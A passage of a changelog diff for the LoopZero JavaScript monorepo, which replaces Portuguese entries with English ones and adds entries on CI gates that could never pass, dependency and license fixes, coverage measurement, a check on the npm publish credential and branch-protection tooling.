+  The cost was concrete: the peer forced pnpm to auto-install the **published** copy of `loopzero-agents` next to the workspace sibling, which in turn brought published `loopzero-http` and `loopzero-presenter`. Three copies of packages this repository builds, in its own production tree.
 
-  Foi o Knip quem apontou, e só depois da remoção do job — o tipo de consequência de segunda ordem que só aparece quando os gates estão verdes o suficiente para serem lidos.
+  **"Dynamic" and "optional" were never a way out.** They change *when* the module is needed, never *whether* the package depends on it: the manifest declared the peer, and the package manager acts on the manifest.
 
-### Removed
-- **O job de CI `Dependency review`, impossível de passar e redundante (backlog B-M67-15).** A `actions/dependency-review-action` precisa do dependency graph do GitHub, que em repositório privado exige licença de Advanced Security — medido, `security_and_analysis: null`. Todo run terminava em *"Dependency review is not supported on this repository"*, independentemente do diff.
+  The fix inverts instead of satisfying. `LoopZeroAppOptions.agentRuntime` declares the slice of the agent layer `LoopZeroApp` needs, and the caller provides it: DIP with wiring at the composition root. Anyone who passes `agents` without `agentRuntime` gets `HttpDecoratorsConfigError` naming the option and showing the wiring line; the alternative would be mounting zero routes and reporting a successful boot.
 
-  O que decidiu a remoção não foi ser impossível, foi ser **redundante**: `fail-on-severity: high` já é o job `Dependency audit (npm audit, high+)`, e `allow-licenses` já é o `License compliance` restaurado, cuja allowlist é superset da que o job declarava. Licenciar GHAS continua uma opção real — traria a visão de diff transitivo que nenhum dos dois substitutos tem — mas é decisão de compra, não de CI.
+  Measured: the three published copies leave the production tree, and `KNOWN_DUPLICATES` shrinks to empty. The guard asked for this on its own, in the "disappeared" direction its docblock promised.
 
-### Removed
-- **O job de CI `e2e-postgres-templates`, que era impossível de passar (backlog B-M67-12).** Ele provisionava um Postgres, empurrava dois schemas e rodava specs Playwright para as fixtures `template-postgres` e `template-saas`. O **ADR 0023** (*default-only template set*) removeu esses templates de propósito, e o job sobreviveu a eles: verificado um a um, **nenhum** artefato que ele citava ainda existia — nem as duas fixtures, nem o `playwright.postgres-templates.config.ts`, nem o plano em `docs/plans/`. O `tsconfig.json` ainda listava o config inexistente no `include`, pelo mesmo apodrecimento.
+  **Contract change for anyone mounting agents through `LoopZeroApp` directly:** `agents: [...]` now requires `agentRuntime: { generateAgentRoutes, createSdkAgentStream }`. Apps that use the `loopzero` framework are not affected.
 
-  Ele apareceu porque a correção de build-before-lint fez a falha **mudar de lugar**: o job parou de morrer no build e passou a morrer no `Push schema` com `drizzle.config.ts file does not exist`. A primeira falha escondia a segunda.
+- **The optional `loopzero-studio` peer moves to `^0.2.0`.** `0.2.0` is the first studio release that declares reachable peers: it required `loopzero-agents@^0.39.0` and `loopzero-sdk@^3.8.0` (seven majors and one major behind what this repository publishes), so **no installation could satisfy it**, and `pnpm install` here warned `unmet peer` on every run. After the bump the warnings disappear.
 
-  Um gate impossível é pior que gate nenhum — ele ensina o time a ignorar vermelho, e foi esse hábito que deixou dois releases seguidos merjarem com 12 checks vermelhos.
-
-### Fixed
-- **O `Dead code (Knip)` passou de cinco seções vermelhas para exit 0 — e o que sobrou eram dois falsos positivos que valia documentar, não silenciar.** Dos 14 achados, **três classes eram reais**: `loopzero-sdk-pty` e `loopzero-sdk-tools` declarados na raiz sem um único import fora de `packages/` (só menções em prosa de comentário), `ai` em `packages/loopzero` sem nenhum consumidor, e **oito tipos exportados que só aparecem no próprio arquivo** — `export` em tipo que ninguém importa é um crachá de API pública sobre algo interno. Verificado antes de mexer: nenhum dos oito está na lista de export dos `.d.ts` publicados, então remover o `export` não tira nada da superfície.
-
-  Os dois restantes ficam, com a razão escrita no local do código. `scanWebSocketRoutes` é consumido por **código gerado**: os adapters de Bun, Cloudflare e Deno emitem `import { scanWebSocketRoutes } from 'loopzero/server'` dentro de template strings, e nenhum analisador estático enxerga uma importação que só passa a existir quando o build escreve o arquivo. Removê-lo mataria o WebSocket desses três deploys **em runtime**, sem teste nem typecheck acusando. `BudgetExceededError` é o alias deprecado mantido por uma major de propósito.
-
-  `pg` e `@types/pg` foram para `ignoreDependencies` pelo mesmo motivo de forma: o único consumidor é um teste, e a config do Knip ignora `**/tests/**` por desenho.
-
-### Fixed
-- **Dois jobs de CI falhavam porque nada era buildado antes deles.** O `Lint + Format` rodava `pnpm install` e ia direto ao `pnpm lint`. As regras type-aware do ESLint resolvem `loopzero-agents` pelo campo `types` do pacote, que aponta para `dist/` — num checkout novo esse diretório não existe, **todo tipo que cruza a fronteira do pacote vira `error`**, e as regras reportam `acts as 'any'` apontando para código de aplicação que não tem defeito nenhum. O `Playwright Postgres templates` buildava só `loopzero`, cujo passo de dts importa `loopzero-agents`: `TS2307 Cannot find module`.
-
-  Passava localmente porque o `dist/` sobra de um build anterior — ou seja, **o gate local vinha dando falsa segurança** por todo o tempo em que esses jobs estiveram vermelhos. Causalidade provada, não inferida: removendo `packages/agents/dist` localmente aparecem exatamente os erros do CI, e restaurando o diretório o lint volta a sair 0.
-
-### Fixed
-- **O `Postgres Jobs CI` voltou a rodar — e as 6 asserções de `SKIP LOCKED` executaram pela primeira vez (backlog B-M67-09, #207).** O workflow estava vermelho desde pelo menos 2026-08-10, em `main` **e** `develop`, 8 runs consecutivos. A causa era `Cannot find package 'pg'`: os seis testes ficavam `skipped` e o job saía 1. O teste de race-safety do dequeue concorrente — o único lugar onde a semântica do `SKIP LOCKED` é verificada contra um Postgres real, já que o `pg-mem` local cobre forma de SQL e não concorrência — **nunca chegou a executar**.
-
-  `pg` não era declarado em nenhum manifest do workspace. O comentário no topo do teste afirmava que o import dinâmico *"keeps the test loadable even when pg isn't installed … resolved from `packages/loopzero` node_modules in CI"*; as duas metades eram falsas — o `beforeAll` explode assim que a suíte roda (e ela roda, porque o único guarda era `skipIf(!POSTGRES_URL)` e o CI seta a variável), e o `packages/loopzero` também não declarava `pg`.
-
-  Além de declarar a dependência, o guarda passa a dizer a verdade: com `POSTGRES_URL` setada, um `pg` ausente é **falha**, não skip. Pular deixaria o job **verde sem uma única asserção ter rodado** — pior do que o vermelho que substitui, porque um gate verde é um gate que ninguém relê. A falha agora é uma só e nomeia a causa numa frase, em vez de um `ERR_MODULE_NOT_FOUND` derrubando o arquivo.
-
-  Verificado contra um Postgres real (`postgres:15-alpine` em container, derrubado na mesma execução): **7 verdes**. Que elas passassem não era garantido — nunca tinham rodado.
-
-### Fixed
-- **O workflow de back-merge passa a fazer o merge em vez de abrir um PR.** A primeira versão abria um PR `main → workspace`, pelo raciocínio de que um merge pode conflitar e um workflow que resolve conflito sem supervisão reescreve o trabalho de alguém sem pedir. O raciocínio continua valendo; o mecanismo não: o repositório tem *"Allow GitHub Actions to create and approve pull requests"* desligado (`can_approve_pull_request_reviews: false`), e a primeira execução falhou com `GitHub Actions is not permitted to create or approve pull requests`. Um workflow vermelho por default não protege nada — treina o time a ignorar vermelho.
-
-  A preocupação com conflito passa a ser honrada pelo próprio merge: o job mergeia **só** quando o git consegue sem conflito, e nunca resolve um. Conflito falha o job alto, que é vermelho legítimo — algo genuinamente precisa de um humano — e não vermelho-por-default. Voltar à forma de PR é mudança de uma linha, no dia em que aquela configuração for ligada.
+  The studio also started declaring `license: Apache-2.0` and shipping the text in the tarball (getloopscale/loopzero-studio#13), closing the second of the three violations [#213](https://github.com/getloopscale/loopzero/issues/213) measured.
+- **The `loopzero-sdk` floor becomes `^4.49.0`: consumers need `loopzero-sdk >= 4.49.0` (M67).** This is an **installation** contract change: `loopzero` and `loopzero-presenter` publish the SDK as a `peerDependency`, so an app pinned below 4.49.0 now fails peer resolution. The floor is not a preference: it is the lowest published version in which the config/trust/wiring family exists. Measured by downloading and running `grep` on the `dist/` of each tarball: 4.40.0 has 0 of the 7 symbols, 4.45.0 has 1, 4.47.0 has 4, 4.48.0 has 6, **4.49.0 has 7**. A side effect in favor of those who upgrade: 4.41.1 and 4.42.1 fix containment of `@path` and symlink imports, so staying on 4.40.0 meant staying exposed to both. (ADR 0060)
+- **`loopzero-presenter` is now tested against the range it declares.** It declared peer `^4.40.0` and dev `^3.8.0`: its green suite exercised a major that could not contain what the peer promised. Measured during the milestone: the workspace really did carry two copies of the SDK, 4.40.0 and 3.8.0. (ADR 0062)
 
 ### Added
-- **Duas metades de um gate de release que quase deixou passar um artefato sob versão já publicada (backlog B-M67-07).** No M67, o `pnpm version-packages` computou `loopzero-agents@7.5.0` — uma versão que o npm tinha havia dois dias, com outro conteúdo. A causa foi base velha: o commit de release aterrissou em `main`, o `workspace` nunca recebeu o back-merge, então os changesets já consumidos continuavam no disco e o bump foi recomputado.
-
-  `scripts/verify-version-not-published.mjs` roda dentro do `pnpm version-packages`, depois de as versões serem escritas e antes de qualquer tag ou publish, e recusa alto quando o registry já tem a versão computada. Ele verifica **só** os pacotes cuja `version` difere do `HEAD`: varrer o workspace inteiro acusa pacotes intocados, que naturalmente estão na versão que publicaram por último. A decisão é pura, com o lookup do registry injetado, e testada contra o caso literal do M67.
-
-  Por que não confiar no npm para recusar: o `changeset publish` **pula** uma versão que encontra no registry. O release reporta sucesso publicando nada, e o CHANGELOG e a tag locais ficam afirmando um número cujo conteúdo não é o que foi ao ar. O modo silencioso é o perigo.
-
-  `.github/workflows/release-backmerge.yml` fecha a outra metade: a cada push em `main`, abre um PR `main → workspace` quando o `workspace` está atrás. Alvo `workspace` e não `develop` porque `develop` integra e nunca origina (`git-safety.md` § 1); PR e não push porque um merge pode conflitar, e um workflow que resolve conflito sem supervisão reescreve trabalho alheio sem pedir.
+- **The SDK's config/trust/wiring family crosses `loopzero-agents` (M67).** `foldLayers`, `verifyLayerOrdering`, `applySecurityFloor`, `resolveTrustPosture`, `auditEnvReachability`, `recordWiring`, and the types `WiredEntity` and `ToolResultContentBlock`. M63 declared this boundary closed; it was not, and the real consumer broke its own unbreakable rule **six times in production** to reach exactly this family. A team that breaks its own rule instead of reimplementing is the strongest signal that the door, not the will, was what was missing.
+- **The coverage gate now requires a verdict for the SDK root barrel** (`packages/agents/tests/unit/root-bar-coverage.test.ts`). The omission survived **nine consecutive minors** because the existing gate enumerates the 31 *subpaths* and these symbols live in the `.` entry, which no gate covered: the instrument had a narrower scope than the property it claimed. The 84 root barrel values now have a written decision: 28 `in` verified by referential identity, 56 `out` with a reason. (ADR 0061)
+- **Three session primitives and one sandbox primitive now cross**, brought by the new floor: `classifySessionArtifact` + `SessionArtifact` and `atomicWriteTempTarget` (`/persistence`), `writableRootsFor` (`/sandbox`), `assertSecureModes` (`/auth`). `classifySessionArtifact` deserves a note: the roadmap planned to **write it** under another name, and it already existed in the SDK. The discovery came from the DISCOVER cycle and avoided a reimplementation.
 
 ### Fixed
-- **Os dois últimos vermelhos do B-M67-01, que tinham decisão de produto por trás (itens 7 e 8).** O teste de paridade in-process↔HTTP mockava `'loopzero-agents'` — a barra pública — enquanto o SUT importa de `./bridge/agent-endpoint.js`, um caminho relativo: o duplo nunca interceptava nada e o `compileAgentModule` real recusava o módulo sintético. Repontado, com um piso anti-vacuidade que conta as chamadas do duplo — sem ele, o próximo refactor do caminho volta a exercitar o código real em silêncio.
 
-  O outro afirmava que o leitor de stream deve **terminar limpo** num chunk de erro. O loopzero#136 decidiu o oposto e a implementação seguiu (`read-message-stream.ts`: *"thrown, never swallowed"*). Terminar limpo deixaria o consumidor com um turno truncado e nenhum sinal de que ele falhou — o modo silencioso que `.claude/rules/error-handling.md` proíbe. O teste foi alinhado ao contrato vigente (recusa tipada, com a mensagem que o servidor reportou) preservando o que ele sempre protegeu: o texto parcial produzido **antes** do erro já chegou ao consumidor. Falhar alto não pode significar engolir o que já era verdade.
+- **The tests' build helper decided per call, and the window expired mid-suite (backlog B-M72-01).** `tests/unit/r3a-emitted-bundle-node-free.test.ts` and `tests/smoke/import-validation.test.ts` failed intermittently in the full suite and always passed in isolation: three measured occurrences, one of them with `dist/cli/index.js` simply **missing**.
 
-- **O gate de pnpm 11 deixou de falhar sem dizer por quê.** Ele engolia o stderr do `pnpm install` (`catch {}`) e falhava com um `expected false to be true` sem diagnóstico. A causa real não é o pnpm nem a dica `onlyBuiltDependencies` que ele guarda: entre `changeset version` e `changeset publish`, o template pina as versões do workspace que o registry ainda não tem, e todo scaffold fica ininstalável. O vermelho continua — é honesto — mas agora nomeia os pins não publicados e diz que a causa é a janela de publish.
+  The cause was **captured, not inferred**: a watcher on the directory plus a `ps` snapshot at the moment of the disappearance showed `pnpm --filter loopzero build` → `tsup`, triggered by the shared helper. `tsup` cleans the output directory before writing, so every in-flight reader saw a missing or partial `dist/`.
 
-### Fixed
-- **Quatro guardas voltaram a guardar (backlog B-M67-01, itens 9–15).** Todos vermelhos por default há vários milestones, cada um por uma causa mecânica diferente e nenhuma delas um defeito de produto:
+  **The helper's docblock already named this race** and its mutex was written for it, but the mutex serializes **writers among themselves**, and that was never the failure. `hasFreshBuild()` was evaluated **per call**, against a 10-minute window, and a full run takes about that long: two callers in the same run got different answers, and the later one rebuilt underneath the earlier one. The four readers were inside the protocol the whole time; it was the guard that had a narrower scope than the property it appeared to protect.
 
-  - **O guarda do invariante do harness lia um arquivo que não existe mais.** O M49 (`bb1f4a51`) deletou o tradutor inline e o substituiu por `present-ui-message-stream.ts`; a lista não foi repontada. O efeito é pior do que "um teste vermelho": o `ENOENT` derrubava o arquivo inteiro, então os **outros cinco** arquivos do harness deixaram de ser verificados junto — um teste que estoura não reporta o que teria passado. Repontado, e com uma asserção de existência que falha dizendo "a lista está velha" em vez de `ENOENT`.
-  - **O gate de clean-break acusava um símbolo que ninguém reintroduziu.** `messagesToAgentEvents` — do caminho ai-free do TUI — casava com o padrão `AgentEvent` por conter a substring. Delimitado por `\b`.
-  - **O índice de fixtures apontava para `onda1-hello-loopzero`;** o diretório chama-se `wave1-hello-loopzero` desde a tradução. Uma linha órfã e um diretório sem linha, pelo mesmo motivo.
-  - **O guarda de marcador de tarefa acusava a si mesmo, de lado.** O `no-ptbr.test.ts` explica, num comentário, que isenta o `task-marker.test.ts` por causa de "um marcador `TODO:` em inglês" — e a explicação **é** um marcador em comentário. A isenção passa a ser recíproca, porque a razão é: um gate cuja prosa explica o que ele procura não pode ser o que ele procura.
-  - **O `ls-lint` levava 112 s e estourava o timeout de 30 s.** A causa não era o `ls-lint`: o `.ls-lint.yml` declara só `packages/loopzero/src`, mas o walker desce a árvore inteira antes de filtrar, e as zonas de estudo read-only do ciclo tinham **74.502 arquivos de terceiros**. O teste ficava verde quando ninguém estava pesquisando e vermelho quando alguém estava — a pior forma de flakiness. Zonas adicionadas ao `ignore`: **2,59 s → 0,05 s** medidos.
+  The decision is now **one per process**. Checked with the same instrument that caught the culprit: **zero disappearances** where there used to be one per run.
+- **The `License compliance` gate called a script that did not exist, and never checked a single license (backlog B-M67-13).** `scripts/check-licenses.mjs` was deleted inside `efe63edf` ("Release v0.4.0"), a commit large enough for the loss to go unnoticed; `package.json` and the CI job kept calling it, and the result was `MODULE_NOT_FOUND` on every run. Restored with the original policy verbatim, and with the **decision** extracted as a pure function over an injected set. The previous form wrapped `execSync` around the same logic and could only be exercised end to end, so a defect in handling SPDX expressions would have been invisible.
 
-### Fixed
-- **`loopzero-agents` parou de declarar `loopzero-sdk-tools` e `loopzero-sdk-pty` em dois lugares com ranges diferentes (backlog B-M67-01, item 6).** Os dois viviam em `dependencies` **e** em `devDependencies` — `sdk-pty` como `>=0.2.0 <1.0.0` num bucket e `^0.2.0` no outro. A suíte rodava contra uma versão e o consumidor instalava outra; é o mesmo modo de falha que o ADR 0062 documentou no presenter. As entradas de `devDependencies` foram removidas: o bucket correto é `dependencies`, porque `loopzero-agents/tools` re-exporta `loopzero-sdk-tools` **estaticamente** — uma cópia ausente quebraria o subpath no import, não degradaria.
+  As soon as it ran again, it found **four production packages with no declared license**. One is third-party (`khroma@2.1.0`, which ships the MIT `license` file and only forgets the manifest field); **the other three are ours**: `loopzero-agents@1.0.0`, `loopzero-sdk-pty@0.3.0` and `loopzero-studio@0.1.0`, all published without `license` while their source repos are Apache-2.0. An npm package without that field is all rights reserved for whoever installs it: the grant travels in the artifact, not on GitHub.
 
-  No mesmo manifest, `peerDependenciesMeta` marcava os dois como peers opcionais sem que existisse `peerDependencies` correspondente. Metadata órfã: o cliente npm só a lê para qualificar um peer declarado, então o manifest publicado afirmava uma opcionalidade que nunca existiu. Removida, e agora guardada — toda chave de `peerDependenciesMeta` precisa de peer correspondente.
-
-  O guarda que deveria ter pego isso (`test_sdk_tools_peer_is_closed_caret`) exigia o literal `peerDependencies['loopzero-sdk-tools'] === '^0.11.0'`, estava vermelho por default desde a mudança de bucket, e a linha andou 15 minors por baixo dele. Passa a afirmar a propriedade — nenhum range da família SDK aberto (em `dependencies` também, não só em peers), um bucket por manifest, `peerDependenciesMeta` coerente.
+  `packages/agents` now declares `Apache-2.0` at the source. The others need a republish in the sibling repos, and `loopzero-agents@1.0.0` **cannot be fixed**: npm tarballs are immutable, and that copy only leaves the tree when `loopzero-studio` stops pulling it.
 
 ### Fixed
-- **Os guardas do peer `loopzero-ui` deixaram de exigir uma linha descontinuada de propósito (backlog B-M67-01, itens 1–4).** Eles fixavam os literais `0.14.x` / `0.18.x` / `0.19.0` / `^1.0.0`. O commit `f09fbbac` estreitou o peer para `^1.1.0` e derrubou as cláusulas 0.x conscientemente, no pivot AI-exclusive — e os quatro testes ficaram vermelhos **por default**. Um guarda permanentemente vermelho não protege nada: ele treina o time a ignorar vermelho. Passam a afirmar **coerência com o template canônico** (o piso do peer não pode ficar acima do piso que o template pina), que é a propriedade que sempre quiseram expressar, e não precisam de edição quando a linha legitimamente avança.
+- **`Bundle budget` never measured a bundle (backlog B-M67-14).** The `BUNDLE_FIXTURE` default was the **monorepo root**, which is not a LoopZero app: `npx loopzero build` had nothing to build, `|| true` swallowed the failure, and the gate exited 2 with *"build output not found"*, a budget nobody was ever under, neither above nor below. The test's own docblock already stated the correct intent (*"runs `loopzero build` against fixtures/template-default"*); only the code disagreed.
 
-  A reescrita expôs um defeito real que o literal escondia: o template pinava `loopzero-ui@^1.0.0` enquanto o peer exigia `^1.1.0`. Com `latest` em 1.3.2 o install passa; com um lockfile resolvendo o piso do template, `npm install` quebra com ERESOLVE — exatamente o modo de falha que o V3-2 criou o guarda para pegar. O template passa a pinar `^1.1.0`.
+  Every existing test passed `BUNDLE_FIXTURE` explicitly, so none ever exercised the default: the gap that let this survive. A new test pins the property: the directory the script picks on its own must be a real app (`package.json` + `app/` + `loopzero.config.ts`).
 
-  A checagem de pertinência ao range também estava errada: ela aproximava caret por "compartilha o major", então `^1.1.0` "aceitava" `1.0.0`. A primeira versão da correção ficou **verde pelo motivo errado** por causa disso. A helper agora implementa a semântica de caret do npm (piso inclusive, janela até o major seguinte; para `0.x`, o caret fixa o minor) e tem lente negativa própria — seis formas que não são caret têm de ser recusadas.
+  The script also stopped discarding the evidence: it keeps the build output and prints it when the assets do not show up, instead of reporting only the symptom. First real measurement: **223 KB gzipped against a 350 KB budget**.
 
 ### Fixed
-- **O detector de fabricação de símbolo consultava o registry com o especificador inteiro.** Para um import scoped com subpath — `loopzero-sdk/errors` — ele perguntava ao npm por `loopzero-sdk/errors`, que responde **HTTP 405**, lido como "ambíguo" e reportado como `symbol_fab_unverifiable`. O barrel de `loopzero-agents` sozinho tem 8 imports dessa forma, e o ruído era suficiente para limitar o `/plan-confidence` a 70 num plano sem nenhum problema de import. O nome correto já estava computado uma linha acima.
-- **O mesmo detector não pulava especificadores `virtual:`.** Módulos virtuais do Vite/Rollup são resolvidos por plugin em build e nunca publicados; consultá-los no registry só pode dar "não existe". O prefixo pertence ao lado de `node:`, que já era pulado pelo mesmo motivo. Os ADRs **0033, 0034 e 0035** dispensaram este mesmo achado três vezes, e os três nomearam esta correção como a durável antes de adiá-la.
-- **O guarda da fixture `template-default` deixou de congelar uma major.** Ele exigia `^2.x` do SDK enquanto o template canônico que a fixture espelha já pinava `^4.50.0` — os dois lados obsoletos, em direções opostas. Mover o literal de `^2.` para `^4.` apenas empurraria o apodrecimento uma casa; o guarda passa a afirmar **coerência entre fixture e template**, que é a propriedade que ele sempre quis expressar.
+- **Coverage now measures what its name promises: 62,73% → 84,96%, without writing a single test (backlog B-M67-20).** The root `vitest.config.ts` ran **only** `tests/**` and counted coverage for **all** `packages/*/src/**`: the **216 test files** under `packages/*/tests/**` never entered the numerator while the sources they cover stayed in the denominator. `agents/src/auth` showed 0% even though it has four passing suites, and I was one step away from writing redundant tests for it.
+
+  The run now declares `projects` and aggregates the four suites: **5 697 tests** against 4 236, and the gate exits **exit 0**. The 80% threshold was never wrong; the measurement was.
+
+  This required moving `packages/{presenter,agents,http}` from `vitest@^3.2.6` to `^4.1.9`, measured package by package before committing. The migration cost two defects, and **both were real**: a test that blew its 5 s by importing eslint (the cost is the import, not the assertion), and the `decorator-fullstack` fixture that **had no `package.json`** despite being in `pnpm-workspace.yaml`, so nothing linked the `loopzero-http` it consumes. vitest 3 hid both.
+
+### Fixed
+- **The whole suite went green: 4237 tests passing, zero failing.** The last red was the `ci-workflow.test.ts` guard, which pinned the Node matrix as the literal `[20, 22]` and therefore **held on to** the leg the product refuses at runtime: the ninth case, in this session, of a guard that froze the literal instead of the property and started blocking instead of protecting. It now asserts coherence with `engines.node`.
+
+  With that, `Coverage gate` reported a number for the first time, and the number is wrong. The root `vitest.config.ts` runs **only** `tests/**` but counts coverage for **all** `packages/*/src/**`: the **216 test files** that live under `packages/*/tests/**` never run in that run, while the sources they cover enter the denominator. `agents/src/auth` shows 0% even though it has four passing test suites.
+
+  Recorded as B-M67-20 **with the cause fixed before any test is written**: raising it from 62% without fixing the measurement would be moving a number that measures the wrong thing. Side finding: `packages/{agents,http,presenter}` use `vitest@^3.2.6` against `^4.1.9` at the root, and the 4.x provider breaks on the 3.x runner, so any unification runs into that first.
+
+### Removed
+- **The Node 20 leg of the test matrix (backlog B-M67-19).** Every manifest declares `engines.node: ">=22.12.0"`, and the CLI does not just warn, it **refuses**: `[loopzero preflight] loopzero requires node >= 22.12.0 (you are running v20.20.2)`. The leg exercised a configuration the product explicitly does not support, and every test that invokes the CLI failed there by design.
+
+  It only showed up now because those tests used to die earlier, at the `pnpm exec loopzero` that did not resolve the bin. Fixing the resolution let the CLI run, and the engine floor became visible: the third time in this cycle that a fix made the failure **move** and reveal the real one. Restoring a second version first requires deciding to support it.
+
+### Added
+- **The branch protection policy became a versioned, verifiable artifact (backlog B-M67-10).** `CLAUDE.md` § 4 and `git-safety.md` § 1 say the same thing twice: the local hook guarantees that work **starts** on `workspace`; branch protection is what makes the **PR mandatory**. This repository has the first guarantee and not the second: a `git push origin main` works today. The intended policy lived only in an issue's prose, and prose cannot be compared with reality.
+
+  `.github/branch-protection.json` holds the spec; `pnpm protect:branches` compares it with the API and **only writes with `--apply`**, since applying protection is an administrative change on a shared repository, never a side effect of running a tool. 11 tests cover the spec and the comparator, including drift in **both** directions: a check required on the server that nobody put in the spec is a rule nobody reviewed.
+
+  `required_status_checks.contexts` starts **empty on purpose**: requiring a check that does not pass turns a missing gate into a locked gate, and this cycle spent the day removing gates that were impossible by construction. `workspace` stays out, because protecting it would break the branch the rules say to use.
+
+- **A guard against published copies of our own packages in the production tree (backlog B-M67-03).** `loopzero-studio@0.1.0` drags in `loopzero-agents@1.0.0` and `loopzero-http@1.0.0`: two versions of the same contract in the same tree, where the tests exercise one and the consumer can reach the other. It is the generalization of the defect ADR 0062 recorded for the SDK, and the source of the only #213 license violation that a republish cannot fix.
+
+  The guard **does not require zero**, since requiring zero would be red by default when the fix is the studio migration, seven majors in another repository. It asserts on **change**: a new duplicate fails, and when the studio migrates the test also fails, asking for the list to shrink. No exemption outlives its reason.
+
+### Added
+- **A preflight that refuses a release the credential cannot finish (backlog B-M67-08).** The M67 release ran all the way through (build, version, tag, GitHub release) and died at the last step with `E404 … PUT`. Nothing was published, while `main` was left with a tag and a CHANGELOG claiming three new versions.
+
+  **The cause was the shape of the credential, not its authority.** The token came as the environment variable `npm_config_//registry.npmjs.org/:_authToken=…`: npm honors that shape for **reads** (`whoami` and `owner ls` worked) and does not apply it on the **write** path. The `PUT` went out anonymous, and the registry answers an unauthenticated write with **404 instead of 403**, so as not to leak whether the package exists. It is the same status for "you cannot" and "you are nobody", and that is exactly what made the wrong diagnosis so easy.
+
+  The gate checks what actually failed: whether the credential is on the write path. It does **not** try to infer authority. The first version tried to, via `npm access list packages <nome>`, an org endpoint while `getloopscale` is a user, and it returned 403 for any token. A gate whose oracle cannot tell apart the failure it filters produces confident, wrong verdicts.
+
+### Fixed
+- **A guard made assertions about a file that `.gitignore` excludes (backlog B-M67-18).** `cli-env-wiring.test.ts` checked that the `zero-config-env` fixture has a `.env` with `OPENROUTER_API_KEY`, but that `.env` is gitignored, and rightly so: a repository that starts committing `.env` loses the habit that keeps the real ones out. The guard passed on this machine, where an earlier run had left the file, and failed on **every clean checkout**. A guard that depends on untracked state does not check the repository, it checks the machine.
+
+  `.gitignore` already said what the intended shape was: line 26 carries the negation `!.env.example`; the template had just never been written. Created, and the guard now asserts on it. A second test ensures the template values stay obviously fake, since it is the only committed file in this fixture and therefore the only place a real credential could land silently.
+
+### Fixed
+- **The fixture build now invokes the CLI by its resolved path, instead of asking the package manager to find it (backlog B-M67-17).** `pnpm exec loopzero build` failed in CI for three runs in a row with `ERR_PNPM_RECURSIVE_EXEC_FIRST_FAIL Command "loopzero" not found`, while it passed locally **with the same pnpm** (9.15.0, pinned by `packageManager`) and the same lockfile (verified, including that `--frozen-lockfile` is up to date). The shim exists in the fixture on both sides, so the difference was never the artifact: it was the **resolution**, and the error names it.
+
+  `pnpm exec` (and the equivalent `npx` in `check-bundle-budget.sh`) is an indirection whose only job is to locate a binary whose path this repository already knows. Removing it eliminates the failure mode **by construction**, not by guesswork. The only remaining possibility (the CLI not being built) became an actionable sentence instead of a `Command not found`.
+
+### Fixed
+- **The helper that builds the fixture stopped discarding the build's explanation (backlog B-M67-17).** `buildTemplateDefaultOnce()` runs `pnpm exec loopzero build` with `stdio: 'pipe'` and captured nothing on error, so a failure reached the log as `Error: Command failed: pnpm exec loopzero build` and nothing else. The test fails in CI and passes locally, and for three consecutive runs the only available information was that it had failed.
+
+  It is the same oracle defect as in `check-bundle-budget.sh` and `pnpm-11-compat`: the gate throws away the evidence and reports the symptom. It now rethrows with `stdout`/`stderr` attached. The cause remains unknown **on purpose**: it does not reproduce here, and inventing a plausible fix for a defect that does not reproduce is the opposite of fixing it.
+
+### Changed
+- **The dependency audit gate now declares both scopes, instead of silently measuring only one (backlog B-M67-11).** `check:audit` ran `pnpm audit --prod --audit-level=high` and nothing else. The choice is defensible (a `high` CVE in a production dep travels to every consumer of the framework, one in `eslint` does not) but it had never been **declared**, so the dev-side number was simply not measured. Measured for the first time: `--prod` gives 6 advisories and **zero high**; the full tree gives 23 with **16 high**, all algorithmic complexity / DoS inside build tooling.
+
+  The asymmetry is now explicit: production **blocks**, dev is **reported** with a number and a reason in a `::warning::` that GitHub renders on the PR. Dev does not block because the 16 arrive transitively and depend on upstream releases; blocking would leave the gate permanently red, which is the failure this cycle spent the day undoing. Not blocking can never mean not knowing.
+
+### Removed
+- **`drizzle-kit`, `drizzle-orm` and `postgres` from the root devDependencies.** They were there for the `e2e-postgres-templates` job, removed above; with it gone, the three were left without a consumer. The remaining references in the code are **template strings**: `import { eq } from 'drizzle-orm'` that `generate-resource` **emits** for the user's app, and an `assertBinExists(cwd, 'drizzle-kit')` that checks **the consumer's** `cwd`, not ours. No real `import` in the repository. The matching entries in `knip.ignoreDependencies` went with them, because an ignore for something that no longer exists is noise that outlives whoever understood it.
+
+  Knip is what pointed it out, and only after the job was removed: the kind of second-order consequence that only shows up when the gates are green enough to be read.
+
+### Removed
+- **The `Dependency review` CI job, impossible to pass and redundant (backlog B-M67-15).** `actions/dependency-review-action` needs GitHub's dependency graph, which on a private repository requires an Advanced Security license (measured: `security_and_analysis: null`). Every run ended with *"Dependency review is not supported on this repository"*, regardless of the diff.
+
+  What decided the removal was not that it was impossible, it was that it was **redundant**: `fail-on-severity: high` is already the `Dependency audit (npm audit, high+)` job, and `allow-licenses` is already the restored `License compliance`, whose allowlist is a superset of the one the job declared. Licensing GHAS is still a real option (it would bring the transitive diff view neither replacement has) but it is a purchasing decision, not a CI one.
+
+### Removed
+- **The `e2e-postgres-templates` CI job, which was impossible to pass (backlog B-M67-12).** It provisioned a Postgres, pushed two schemas and ran Playwright specs for the `template-postgres` and `template-saas` fixtures. **ADR 0023** (*default-only template set*) removed those templates on purpose, and the job outlived them: checked one by one, **none** of the artifacts it cited still existed, not the two fixtures, not `playwright.postgres-templates.config.ts`, not the plan in `docs/plans/`. `tsconfig.json` still listed the missing config in `include`, from the same rot.
+
+  It surfaced because the build-before-lint fix made the failure **move**: the job stopped dying at the build and started dying at `Push schema` with `drizzle.config.ts file does not exist`. The first failure hid the second.
+
+  An impossible gate is worse than no gate: it teaches the team to ignore red, and that habit is what let two releases in a row merge with 12 red checks.
+
+### Fixed
+- **`Dead code (Knip)` went from five red sections to exit 0, and what remained were two false positives worth documenting, not silencing.** Of the 14 findings, **three classes were real**: `loopzero-sdk-pty` and `loopzero-sdk-tools` declared at the root without a single import outside `packages/` (only mentions in comment prose), `ai` in `packages/loopzero` with no consumer, and **eight exported types that only appear in their own file** (an `export` on a type nobody imports is a public-API badge on something internal). Checked before touching anything: none of the eight is in the export list of the published `.d.ts`, so removing the `export` takes nothing off the surface.
+
+  The remaining two stay, with the reason written at the code site. `scanWebSocketRoutes` is consumed by **generated code**: the Bun, Cloudflare and Deno adapters emit `import { scanWebSocketRoutes } from 'loopzero/server'` inside template strings, and no static analyzer sees an import that only comes into existence when the build writes the file. Removing it would kill WebSocket in those three deploys **at runtime**, with no test or typecheck complaining. `BudgetExceededError` is the deprecated alias kept for one major on purpose.
+
